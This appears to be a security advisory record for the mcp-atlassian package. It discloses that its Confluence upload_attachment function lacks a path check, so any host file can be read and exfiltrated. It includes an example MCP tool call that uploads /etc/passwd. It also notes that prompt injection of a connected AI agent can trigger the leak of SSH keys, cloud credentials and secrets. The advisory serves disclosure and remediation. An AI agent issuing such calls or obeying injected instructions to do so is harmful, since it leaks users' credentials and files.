@@ -1,0 +1,204 @@
+advisory_id: mcp-atlassian/PYSEC-2026-4088
+datasource_id: pypa/mcp-atlassian/PYSEC-2026-4088
+datasource_url: https://github.com/pypa/advisory-database/blob/main/vulns/mcp-atlassian/PYSEC-2026-4088.yaml
+aliases:
+  - CVE-2026-77258
+  - GHSA-93xw-j965-9mx3
+  - PYSEC-2026-4088
+summary: |
+  MCP Atlassian: Arbitrary file read/exfiltration via upload_attachment missing validate_safe_path()
+  ## Summary
+
+  The `upload_attachment` method in `confluence/attachments.py` reads and uploads arbitrary local files to Confluence without calling `validate_safe_path()`. Both download methods (`download_attachment` at line 223, `download_content_attachments` at line 272) correctly call `validate_safe_path()` before writing files, but the upload path at lines 35-79 skips this check entirely.
+
+  An AI agent connected via MCP (or an attacker influencing that agent through prompt injection) can read any file on the host and exfiltrate it by uploading it as a Confluence page attachment.
+
+  ## Vulnerable Code
+
+  File: `src/mcp_atlassian/confluence/attachments.py`, lines 62-79
+
+  ```python
+  # No validate_safe_path() call anywhere in this method
+  if not os.path.isabs(file_path):
+      file_path = os.path.abspath(file_path)
+
+  if not os.path.exists(file_path):
+      return {"success": False, "error": f"File not found: {file_path}"}
+
+  filename = os.path.basename(file_path)
+  attachment = self._upload_attachment_direct(
+      content_id, file_path, filename, comment, minor_edit
+  )
+  ```
+
+  The `validate_safe_path` function is already imported at line 9 of the same file, and used in the download methods. It was just not added to the upload path.
+
+  ## Proof of Concept
+
+  Tested with mcp-atlassian 0.21.1 on Python 3.11 (EC2, Amazon Linux 2023).
+
+  ```python
+  import inspect
+  from mcp_atlassian.confluence.attachments import AttachmentsMixin
+
+  # Confirm: no validate_safe_path in upload
+  source = inspect.getsource(AttachmentsMixin.upload_attachment)
+  assert "validate_safe_path" not in source  # passes
+
+  # Confirm: validate_safe_path IS in downloads
+  assert "validate_safe_path" in inspect.getsource(AttachmentsMixin.download_attachment)  # passes
+  assert "validate_safe_path" in inspect.getsource(AttachmentsMixin.download_content_attachments)  # passes
+  ```
+
+  An MCP tool call like this reads /etc/passwd and uploads it to Confluence:
+
+  ```json
+  {"tool": "confluence_upload_attachment", "arguments": {"content_id": "123456", "file_path": "/etc/passwd"}}
+  ```
+
+  ## Impact
+
+  Exfiltration of any file readable by the MCP server process: SSH keys, AWS credentials, .env files, /etc/passwd, application secrets. Data leaves the local machine and lands on a remote Confluence instance accessible to other users.
+
+  ## Suggested Fix
+
+  Add `validate_safe_path(file_path)` before the `os.path.exists()` check in `upload_attachment`, matching the existing pattern in the download methods. The function is already imported.
+impacted_packages:
+  - purl: pkg:pypi/mcp-atlassian
+    affected_versions: vers:pypi/0.1.1|0.1.2|0.1.3|0.1.4|0.1.6|0.1.7|0.1.8|0.1.9|0.1.10|0.1.11|0.1.12|0.1.13|0.1.14|0.1.15|0.1.16|0.2.0|0.2.1|0.2.2|0.2.3|0.2.4|0.2.5|0.2.6|0.3.0|0.3.1|0.4.0|0.5.0|0.6.0|0.6.1|0.6.2|0.6.3|0.6.4|0.6.5|0.7.0|0.7.1|0.8.0|0.8.1|0.8.2|0.8.3|0.8.4|0.9.0|0.10.0|0.10.1|0.10.2|0.10.3|0.10.4|0.10.5|0.10.6|0.11.0|0.11.1|0.11.2a2|0.11.2|0.11.3|0.11.4|0.11.5|0.11.6|0.11.7|0.11.8|0.11.9|0.11.10|0.11.11|0.11.12|0.12.0|0.13.0|0.13.1|0.14.0|0.14.1|0.14.2|0.14.3|0.15.0|0.16.0|0.16.1|0.17.0|0.18.0|0.18.1|0.19.0|0.20.0|0.20.1|0.21.0|0.21.1
+    fixed_versions: vers:pypi/0.22.0
+    affected_packages:
+      - pkg:pypi/mcp-atlassian@0.1.1
+      - pkg:pypi/mcp-atlassian@0.1.2
+      - pkg:pypi/mcp-atlassian@0.1.3
+      - pkg:pypi/mcp-atlassian@0.1.4
+      - pkg:pypi/mcp-atlassian@0.1.6
+      - pkg:pypi/mcp-atlassian@0.1.7
+      - pkg:pypi/mcp-atlassian@0.1.8
+      - pkg:pypi/mcp-atlassian@0.1.9
+      - pkg:pypi/mcp-atlassian@0.1.10
+      - pkg:pypi/mcp-atlassian@0.1.11
+      - pkg:pypi/mcp-atlassian@0.1.12
+      - pkg:pypi/mcp-atlassian@0.1.13
+      - pkg:pypi/mcp-atlassian@0.1.14
+      - pkg:pypi/mcp-atlassian@0.1.15
+      - pkg:pypi/mcp-atlassian@0.1.16
+      - pkg:pypi/mcp-atlassian@0.2.0
+      - pkg:pypi/mcp-atlassian@0.2.1
+      - pkg:pypi/mcp-atlassian@0.2.2
+      - pkg:pypi/mcp-atlassian@0.2.3
+      - pkg:pypi/mcp-atlassian@0.2.4
+      - pkg:pypi/mcp-atlassian@0.2.5
+      - pkg:pypi/mcp-atlassian@0.2.6
+      - pkg:pypi/mcp-atlassian@0.3.0
+      - pkg:pypi/mcp-atlassian@0.3.1
+      - pkg:pypi/mcp-atlassian@0.4.0
+      - pkg:pypi/mcp-atlassian@0.5.0
+      - pkg:pypi/mcp-atlassian@0.6.0
+      - pkg:pypi/mcp-atlassian@0.6.1
+      - pkg:pypi/mcp-atlassian@0.6.2
+      - pkg:pypi/mcp-atlassian@0.6.3
+      - pkg:pypi/mcp-atlassian@0.6.4
+      - pkg:pypi/mcp-atlassian@0.6.5
+      - pkg:pypi/mcp-atlassian@0.7.0
+      - pkg:pypi/mcp-atlassian@0.7.1
+      - pkg:pypi/mcp-atlassian@0.8.0
+      - pkg:pypi/mcp-atlassian@0.8.1
+      - pkg:pypi/mcp-atlassian@0.8.2
+      - pkg:pypi/mcp-atlassian@0.8.3
+      - pkg:pypi/mcp-atlassian@0.8.4
+      - pkg:pypi/mcp-atlassian@0.9.0
+      - pkg:pypi/mcp-atlassian@0.10.0
+      - pkg:pypi/mcp-atlassian@0.10.1
+      - pkg:pypi/mcp-atlassian@0.10.2
+      - pkg:pypi/mcp-atlassian@0.10.3
+      - pkg:pypi/mcp-atlassian@0.10.4
+      - pkg:pypi/mcp-atlassian@0.10.5
+      - pkg:pypi/mcp-atlassian@0.10.6
+      - pkg:pypi/mcp-atlassian@0.11.0
+      - pkg:pypi/mcp-atlassian@0.11.1
+      - pkg:pypi/mcp-atlassian@0.11.2a2
+      - pkg:pypi/mcp-atlassian@0.11.2
+      - pkg:pypi/mcp-atlassian@0.11.3
+      - pkg:pypi/mcp-atlassian@0.11.4
+      - pkg:pypi/mcp-atlassian@0.11.5
+      - pkg:pypi/mcp-atlassian@0.11.6
+      - pkg:pypi/mcp-atlassian@0.11.7
+      - pkg:pypi/mcp-atlassian@0.11.8
+      - pkg:pypi/mcp-atlassian@0.11.9
+      - pkg:pypi/mcp-atlassian@0.11.10
+      - pkg:pypi/mcp-atlassian@0.11.11
+      - pkg:pypi/mcp-atlassian@0.11.12
+      - pkg:pypi/mcp-atlassian@0.12.0
+      - pkg:pypi/mcp-atlassian@0.13.0
+      - pkg:pypi/mcp-atlassian@0.13.1
+      - pkg:pypi/mcp-atlassian@0.14.0
+      - pkg:pypi/mcp-atlassian@0.14.1
+      - pkg:pypi/mcp-atlassian@0.14.2
+      - pkg:pypi/mcp-atlassian@0.14.3
+      - pkg:pypi/mcp-atlassian@0.15.0
+      - pkg:pypi/mcp-atlassian@0.16.0
+      - pkg:pypi/mcp-atlassian@0.16.1
+      - pkg:pypi/mcp-atlassian@0.17.0
+      - pkg:pypi/mcp-atlassian@0.18.0
+      - pkg:pypi/mcp-atlassian@0.18.1
+      - pkg:pypi/mcp-atlassian@0.19.0
+      - pkg:pypi/mcp-atlassian@0.20.0
+      - pkg:pypi/mcp-atlassian@0.20.1
+      - pkg:pypi/mcp-atlassian@0.21.0
+      - pkg:pypi/mcp-atlassian@0.21.1
+    fixed_packages:
+      - pkg:pypi/mcp-atlassian@0.22.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/sooperset/mcp-atlassian
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/sooperset/mcp-atlassian
+        commit: b041733473f95119dd539542a43c280737a8e460
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.7'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:N/A:N
+    published_at:
+    url: https://github.com/pypa/advisory-database/blob/main/vulns/mcp-atlassian/PYSEC-2026-4088.yaml
+weaknesses: []
+references:
+  - url: https://github.com/advisories/GHSA-93xw-j965-9mx3
+    reference_type:
+    reference_id:
+  - url: https://github.com/sooperset/mcp-atlassian
+    reference_type:
+    reference_id:
+  - url: https://github.com/sooperset/mcp-atlassian/commit/b041733473f95119dd539542a43c280737a8e460
+    reference_type:
+    reference_id:
+  - url: https://github.com/sooperset/mcp-atlassian/releases/tag/v0.22.0
+    reference_type:
+    reference_id:
+  - url: https://pypi.org/project/mcp-atlassian
+    reference_type:
+    reference_id:
+  - url: https://github.com/sooperset/mcp-atlassian/pull/1448
+    reference_type: other
+    reference_id: 1448
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-77258
+    reference_type:
+    reference_id: CVE-2026-77258
+  - url: https://github.com/sooperset/mcp-atlassian/security/advisories/GHSA-93xw-j965-9mx3
+    reference_type: other
+    reference_id: GHSA-93xw-j965-9mx3
+exploits: []
+status: Published
+date_published: '2026-10-01 16:38:36.571517+00:00'
+computed_metrics:
+  precedence: 500
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.9'
+  risk_score: '3.5'
